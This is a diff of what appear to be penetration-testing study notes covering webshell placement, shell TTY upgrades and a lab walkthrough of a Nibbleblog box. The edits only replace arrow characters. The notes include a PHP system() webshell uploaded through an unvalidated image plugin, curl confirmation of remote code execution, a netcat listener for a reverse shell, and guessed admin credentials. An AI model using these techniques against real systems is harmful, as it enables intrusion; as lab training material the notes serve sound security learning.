@@ -59,7 +59,7 @@ Black-box (little/no info, heaviest recon burden) vs Grey-box (some info given, 
 Default webroots to check when dropping a webshell manually: Apache `/var/www/html/`, Nginx `/usr/local/nginx/html/`, IIS `C:\inetpub\wwwroot\`, XAMPP `C:\xampp\htdocs\`.
 
 ### TTY upgrade: fixing terminal size after the pty trick
-After `python -c 'import pty; pty.spawn("/bin/bash")'` + background/stty/fg, the shell may not fill the terminal. Fix by checking your own terminal's values first (`echo $TERM`, `stty size` → rows cols), then on the shell: `export TERM=xterm-256color` and `stty rows <N> columns <N>`.
+After `python -c 'import pty; pty.spawn("/bin/bash")'` + background/stty/fg, the shell may not fill the terminal. Fix by checking your own terminal's values first (`echo $TERM`, `stty size` -> rows cols), then on the shell: `export TERM=xterm-256color` and `stty rows <N> columns <N>`.
 
 ### Staying organized: sample project folder structure
 ```
@@ -236,7 +236,7 @@ Credentials recovered: `admin:nibbles` (guessed from site/box naming clues, not 
 ```php
 <?php system('id'); ?>
 ```
-Uploaded via the Plugins → "My image" upload field (intended for images only, not validated) → lands at `/nibbleblog/content/private/plugins/my_image/image.php` → confirmed RCE via `curl http://10.129.42.190/nibbleblog/content/private/plugins/my_image/image.php`. Swapped payload for a reverse shell one-liner, caught with `nc -lvnp 9443`, then upgraded TTY with `python3 -c 'import pty; pty.spawn("/bin/bash")'` (note: `python` wasn't installed on this box, only `python3`).
+Uploaded via the Plugins -> "My image" upload field (intended for images only, not validated) -> lands at `/nibbleblog/content/private/plugins/my_image/image.php` -> confirmed RCE via `curl http://10.129.42.190/nibbleblog/content/private/plugins/my_image/image.php`. Swapped payload for a reverse shell one-liner, caught with `nc -lvnp 9443`, then upgraded TTY with `python3 -c 'import pty; pty.spawn("/bin/bash")'` (note: `python` wasn't installed on this box, only `python3`).
 
 **Initial foothold: Metasploit alternate path:**
 ```
